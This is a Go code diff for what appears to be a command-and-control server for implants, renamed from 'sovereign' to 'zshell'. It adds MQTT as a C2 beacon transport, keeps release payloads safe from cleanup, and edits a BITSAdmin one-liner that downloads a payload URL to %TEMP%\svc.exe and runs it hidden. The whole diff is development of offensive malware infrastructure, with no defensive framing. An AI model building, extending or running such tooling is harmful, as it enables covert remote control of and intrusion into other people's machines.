@@ -10,8 +10,8 @@ import (
 	"time"
 
 	"github.com/gin-gonic/gin"
-	"github.com/r0si/sovereign/internal/db"
-	"github.com/r0si/sovereign/internal/obfuscation"
+	"github.com/r0si/zshell/internal/db"
+	"github.com/r0si/zshell/internal/obfuscation"
 )
 
 // implantC2Schemes is the set of transports the generated agents understand.
@@ -21,7 +21,7 @@ var implantC2Schemes = map[string]struct{}{
 	"http": {}, "https": {}, "ws": {}, "wss": {}, "h2c": {},
 	"grpc": {}, "grpcs": {}, "mtls": {},
 	"tcp": {}, "tls": {}, "udp": {}, "quic": {},
-	"icmp": {}, "dns": {}, "ssh": {}, "smb": {},
+	"icmp": {}, "dns": {}, "ssh": {}, "smb": {}, "mqtt": {},
 }
 
 const maxImplantC2Endpoints = 8
@@ -195,6 +195,10 @@ func (s *Server) resolveListenerWith(c *gin.Context, listenerID uint) (*resolved
 		r.C2URL = fmt.Sprintf("h2c://%s:%d", listener.Host, listener.Port)
 		r.Protocol = "http"
 		r.BeaconTransport = "h2c"
+	case "mqtt":
+		r.C2URL = fmt.Sprintf("mqtt://%s:%d", listener.Host, listener.Port)
+		r.Protocol = "mqtt"
+		r.BeaconTransport = "mqtt"
 	default:
 		r.C2URL = fmt.Sprintf("%s://%s:%d", sch, listener.Host, listener.Port)
 		r.Protocol = "http"
@@ -243,8 +247,23 @@ func (s *Server) cleanupOldPayloads() {
 		return
 	}
 	cutoff := time.Now().Add(-HostedPayloadTTL)
+	// Release binaries are served from the same payloads tree but stay valid
+	// until explicitly revoked: never reap a payload directory a release row
+	// still references.
+	protected := map[string]bool{}
+	if s.db != nil {
+		var ids []string
+		if err := s.db.Model(&db.AgentRelease{}).Where("payload_id <> ''").Pluck("payload_id", &ids).Error; err == nil {
+			for _, id := range ids {
+				protected[id] = true
+			}
+		}
+	}
 	for _, e := range entries {
 		if !e.IsDir() {
+			continue
+		}
+		if protected[e.Name()] {
 			continue
 		}
 		subDir := filepath.Join(payloadsDir, e.Name())
@@ -315,7 +334,7 @@ func buildOneLinersWithObfuscation(payloadType, ps1Code, payloadURL, hostPath, p
 			Name: "BITSAdmin",
 			Desc: "Background download via BITSAdmin and execute",
 			Command: fmt.Sprintf(
-				`bitsadmin /transfer sovereign /download /priority high %s %%TEMP%%\\svc.exe & start /b %%TEMP%%\\svc.exe`,
+				`bitsadmin /transfer zshell /download /priority high %s %%TEMP%%\\svc.exe & start /b %%TEMP%%\\svc.exe`,
 				payloadURL),
 		})
 		items = append(items, oneLinerItem{
